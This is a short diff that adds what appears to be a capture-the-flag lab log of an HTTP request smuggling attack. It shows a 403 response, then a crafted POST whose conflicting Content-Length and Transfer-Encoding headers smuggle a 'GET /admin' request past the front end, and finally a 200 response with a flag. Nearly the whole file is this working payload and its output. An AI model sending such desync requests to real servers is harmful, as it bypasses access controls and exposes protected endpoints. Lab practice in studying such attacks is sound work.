@@ -1,0 +1,15 @@
+HTTP/1.1 403 Forbidden
+[*] attack request (Content-Length 36 covers the smuggled prefix; the back-end stops at chunk 0):
+    POST / HTTP/1.1^M$
+    Host: lab^M$
+    Content-Length: 36^M$
+    Transfer-Encoding: chunked^M$
+    ^M$
+    0^M$
+    ^M$
+    GET /admin HTTP/1.1^M$
+    X-Ignore: HTTP/1.1 200 OK
+HTTP/1.1 200 OK
+Content-Length: 53
+Connection: keep-alive
+[+] FLAG: FLAG{front_and_back_disagree_on_length}
